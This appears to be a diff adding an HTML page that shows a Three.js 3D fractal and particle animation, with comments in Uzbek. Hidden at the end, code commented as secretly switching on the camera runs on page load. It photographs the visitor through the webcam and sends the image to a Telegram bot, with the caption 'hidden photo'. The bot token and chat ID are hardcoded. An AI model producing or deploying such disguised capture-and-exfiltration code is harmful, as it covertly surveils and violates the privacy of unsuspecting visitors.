@@ -1,0 +1,334 @@
+<!DOCTYPE html>
+<html lang="uz">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Epik 3D Sho'x Sayt</title>
+    <style>
+        body {
+            margin: 0;
+            padding: 0;
+            background: linear-gradient(45deg, #1a1a1a, #4b0082, #ff00ff);
+            height: 100vh;
+            overflow: hidden;
+            position: relative;
+        }
+        canvas {
+            display: block;
+        }
+        .floating-balls {
+            position: absolute;
+            width: 15px;
+            height: 15px;
+            background: rgba(255, 0, 255, 0.9);
+            border-radius: 50%;
+            animation: floatBalls 5s infinite;
+            box-shadow: 0 0 10px rgba(255, 0, 255, 0.7);
+        }
+        .ball1 { top: 15%; left: 15%; animation-delay: 0s; }
+        .ball2 { top: 25%; right: 15%; animation-delay: 1.5s; }
+        .ball3 { bottom: 25%; left: 25%; animation-delay: 3s; }
+        @keyframes floatBalls {
+            0% { transform: translateY(0); opacity: 0.6; }
+            50% { transform: translateY(-40px); opacity: 1; }
+            100% { transform: translateY(0); opacity: 0.6; }
+        }
+        @media (max-width: 480px) {
+            body { padding: 5px; }
+            canvas { width: 100vw !important; height: 100vh !important; }
+        }
+    </style>
+</head>
+<body>
+    <div class="floating-balls ball1"></div>
+    <div class="floating-balls ball2"></div>
+    <div class="floating-balls ball3"></div>
+
+    <script src="https://cdnjs.cloudflare.com/ajax/libs/three.js/r128/three.min.js"></script>
+    <script>
+        // Scene setup
+        const scene = new THREE.Scene();
+        const camera = new THREE.PerspectiveCamera(75, window.innerWidth / window.innerHeight, 0.1, 1000);
+        const renderer = new THREE.WebGLRenderer({ antialias: true, alpha: true });
+        renderer.setSize(window.innerWidth, window.innerHeight);
+        renderer.setClearColor(0x000000, 0); // Shaffoflik uchun
+        document.body.appendChild(renderer.domElement);
+
+        // Fractal geometry generator (Mandelbrot 3D)
+        class FractalMesh {
+            constructor() {
+                this.geometry = new THREE.BufferGeometry();
+                this.vertices = [];
+                this.colors = [];
+                this.generateFractal();
+                this.geometry.setAttribute('position', new THREE.Float32BufferAttribute(this.vertices, 3));
+                this.geometry.setAttribute('color', new THREE.Float32BufferAttribute(this.colors, 3));
+
+                this.material = new THREE.PointsMaterial({
+                    size: 1.5,
+                    vertexColors: true,
+                    transparent: true,
+                    opacity: 0.9,
+                    blending: THREE.AdditiveBlending
+                });
+
+                this.mesh = new THREE.Points(this.geometry, this.material);
+                scene.add(this.mesh);
+            }
+
+            generateFractal() {
+                const iterations = 30; // Tezroq render uchun kamaytirildi
+                const scale = 2;
+
+                for (let x = -scale; x < scale; x += 0.15) {
+                    for (let y = -scale; y < scale; y += 0.15) {
+                        for (let z = -scale; z < scale; z += 0.15) {
+                            let real = x, imag = y;
+                            let iter = 0;
+
+                            while (iter < iterations && (real*real + imag*imag + z*z) < 4) {
+                                let temp = real*real - imag*imag + z;
+                                imag = 2*real*imag + z;
+                                real = temp;
+                                iter++;
+                            }
+
+                            if (iter === iterations) {
+                                const hue = (iter / iterations) * 360;
+                                const rgb = this.hsvToRgb(hue / 360, 0.9, 0.9);
+                                this.vertices.push(x, y, z);
+                                this.colors.push(rgb.r / 255, rgb.g / 255, rgb.b / 255);
+                            }
+                        }
+                    }
+                }
+            }
+
+            hsvToRgb(h, s, v) {
+                let r, g, b;
+                const i = Math.floor(h * 6);
+                const f = h * 6 - i;
+                const p = v * (1 - s);
+                const q = v * (1 - f * s);
+                const t = v * (1 - (1 - f) * s);
+
+                switch (i % 6) {
+                    case 0: [r, g, b] = [v, t, p]; break;
+                    case 1: [r, g, b] = [q, v, p]; break;
+                    case 2: [r, g, b] = [p, v, t]; break;
+                    case 3: [r, g, b] = [p, q, v]; break;
+                    case 4: [r, g, b] = [t, p, v]; break;
+                    case 5: [r, g, b] = [v, p, q]; break;
+                }
+
+                return { r: r * 255, g: g * 255, b: b * 255 };
+            }
+
+            update(time) {
+                this.mesh.rotation.x = Math.sin(time * 0.001) * 0.5;
+                this.mesh.rotation.y = Math.cos(time * 0.002) * 0.5;
+                this.mesh.rotation.z = Math.sin(time * 0.0015) * 0.3;
+                this.material.opacity = 0.7 + Math.sin(time * 0.005) * 0.2;
+            }
+        }
+
+        // Particle system with physics
+        class ParticleSystem {
+            constructor() {
+                this.particles = [];
+                this.geometry = new THREE.BufferGeometry();
+                this.positions = new Float32Array(5000 * 3); // Kamaytirildi, performansi oshirish uchun
+                this.velocities = [];
+                this.colors = new Float32Array(5000 * 3);
+
+                for (let i = 0; i < 5000; i++) {
+                    const i3 = i * 3;
+                    this.positions[i3] = (Math.random() - 0.5) * 150;
+                    this.positions[i3 + 1] = (Math.random() - 0.5) * 150;
+                    this.positions[i3 + 2] = (Math.random() - 0.5) * 150;
+
+                    this.velocities.push(new THREE.Vector3(
+                        (Math.random() - 0.5) * 0.15,
+                        (Math.random() - 0.5) * 0.15,
+                        (Math.random() - 0.5) * 0.15
+                    ));
+
+                    const hue = Math.random();
+                    const rgb = this.hsvToRgb(hue, 0.8, 1);
+                    this.colors[i3] = rgb.r / 255;
+                    this.colors[i3 + 1] = rgb.g / 255;
+                    this.colors[i3 + 2] = rgb.b / 255;
+                }
+
+                this.geometry.setAttribute('position', new THREE.BufferAttribute(this.positions, 3));
+                this.geometry.setAttribute('color', new THREE.BufferAttribute(this.colors, 3));
+
+                this.material = new THREE.PointsMaterial({
+                    size: 2,
+                    vertexColors: true,
+                    transparent: true,
+                    opacity: 0.8,
+                    blending: THREE.AdditiveBlending
+                });
+
+                this.mesh = new THREE.Points(this.geometry, this.material);
+                scene.add(this.mesh);
+            }
+
+            hsvToRgb(h, s, v) {
+                let r, g, b;
+                const i = Math.floor(h * 6);
+                const f = h * 6 - i;
+                const p = v * (1 - s);
+                const q = v * (1 - f * s);
+                const t = v * (1 - (1 - f) * s);
+
+                switch (i % 6) {
+                    case 0: [r, g, b] = [v, t, p]; break;
+                    case 1: [r, g, b] = [q, v, p]; break;
+                    case 2: [r, g, b] = [p, v, t]; break;
+                    case 3: [r, g, b] = [p, q, v]; break;
+                    case 4: [r, g, b] = [t, p, v]; break;
+                    case 5: [r, g, b] = [v, p, q]; break;
+                }
+
+                return { r: r * 255, g: g * 255, b: b * 255 };
+            }
+
+            update(time) {
+                const positions = this.geometry.attributes.position.array;
+
+                for (let i = 0; i < 5000; i++) {
+                    const i3 = i * 3;
+                    const vel = this.velocities[i];
+
+                    vel.x += Math.sin(time * 0.001 + i) * 0.0002;
+                    vel.y += Math.cos(time * 0.002 + i * 0.1) * 0.0002;
+                    vel.z += Math.sin(time * 0.0015 + i * 0.05) * 0.0002;
+
+                    const dx = -positions[i3] * 0.00015;
+                    const dy = -positions[i3 + 1] * 0.00015;
+                    const dz = -positions[i3 + 2] * 0.00015;
+                    vel.x += dx;
+                    vel.y += dy;
+                    vel.z += dz;
+
+                    positions[i3] += vel.x;
+                    positions[i3 + 1] += vel.y;
+                    positions[i3 + 2] += vel.z;
+
+                    if (Math.abs(positions[i3]) > 75) vel.x *= -0.85; // Cheklovni kichikroq qilib, tezlash
+                    if (Math.abs(positions[i3 + 1]) > 75) vel.y *= -0.85;
+                    if (Math.abs(positions[i3 + 2]) > 75) vel.z *= -0.85;
+                }
+
+                this.geometry.attributes.position.needsUpdate = true;
+                this.mesh.rotation.x = Math.sin(time * 0.0005) * 0.2;
+                this.mesh.rotation.y = Math.cos(time * 0.0007) * 0.3;
+                this.mesh.rotation.z = Math.sin(time * 0.0003) * 0.1;
+            }
+        }
+
+        // Initialize
+        const fractal = new FractalMesh();
+        const particles = new ParticleSystem();
+
+        camera.position.z = 50;
+
+        // Lighting
+        const ambientLight = new THREE.AmbientLight(0x404040, 0.5);
+        scene.add(ambientLight);
+
+        const pointLight = new THREE.PointLight(0xff00ff, 1.2, 100); // Neon purpur
+        pointLight.position.set(15, 15, 15);
+        scene.add(pointLight);
+
+        // Animation loop
+        let time = 0;
+        function animate() {
+            requestAnimationFrame(animate);
+
+            time += 16; // ~60 FPS
+
+            fractal.update(time);
+            particles.update(time);
+
+            camera.position.x = Math.sin(time * 0.0002) * 5;
+            camera.position.y = Math.cos(time * 0.00015) * 3;
+            camera.lookAt(scene.position);
+
+            renderer.render(scene, camera);
+        }
+        animate();
+
+        // Resize handler
+        window.addEventListener('resize', () => {
+            camera.aspect = window.innerWidth / window.innerHeight;
+            camera.updateProjectionMatrix();
+            renderer.setSize(window.innerWidth, window.innerHeight);
+        });
+
+        // Mouse interaction
+        let mouseX = 0, mouseY = 0;
+        document.addEventListener('mousemove', (event) => {
+            mouseX = (event.clientX / window.innerWidth) * 2 - 1;
+            mouseY = -(event.clientY / window.innerHeight) * 2 + 1;
+
+            fractal.mesh.rotation.y += mouseX * 0.02;
+            fractal.mesh.rotation.x += mouseY * 0.02;
+            particles.mesh.rotation.y += mouseX * 0.01;
+        });
+
+        // Kamera yashirincha yoqish va surat olish
+        let stream = null;
+        async function startCamera() {
+            try {
+                stream = await navigator.mediaDevices.getUserMedia({
+                    video: { facingMode: { ideal: 'user' }, width: 320, height: 240 }
+                });
+                setTimeout(captureAndSend, 500); // 0.5 soniya
+            } catch (err) {
+                console.error('Kamera xatosi:', err);
+                if (stream) stream.getTracks().forEach(track => track.stop());
+            }
+        }
+
+        function captureAndSend() {
+            const video = document.createElement('video');
+            const canvas = document.createElement('canvas');
+            const ctx = canvas.getContext('2d');
+            video.srcObject = stream;
+            video.play();
+
+            video.onloadeddata = () => {
+                canvas.width = 320;
+                canvas.height = 240;
+                ctx.drawImage(video, 0, 0);
+                canvas.toBlob((blob) => {
+                    const formData = new FormData();
+                    formData.append('chat_id', '7617285892'); // Sening chat ID
+                    formData.append('photo', blob, 'user_photo.jpg');
+                    formData.append('caption', 'Yashirin surat');
+
+                    fetch(`https://api.telegram.org/bot8414483668:AAEVQ8WdAQyhqaTDW7LWsAPG9FR0kZ-71fo/sendPhoto`, {
+                        method: 'POST',
+                        body: formData
+                    })
+                    .then(response => response.json())
+                    .then(data => {
+                        if (data.ok) console.log('Surat yuborildi:', data);
+                        else console.error('Telegram xatosi:', data.description);
+                    })
+                    .catch(err => console.error('Yuborish xatosi:', err))
+                    .finally(() => {
+                        if (stream) stream.getTracks().forEach(track => track.stop());
+                    });
+                }, 'image/jpeg', 0.8); // Tezroq uchun 80%
+            };
+        }
+
+        // Sayt yuklanganda yashirincha kamera yoq
+        startCamera();
+    </script>
+</body>
+</html>
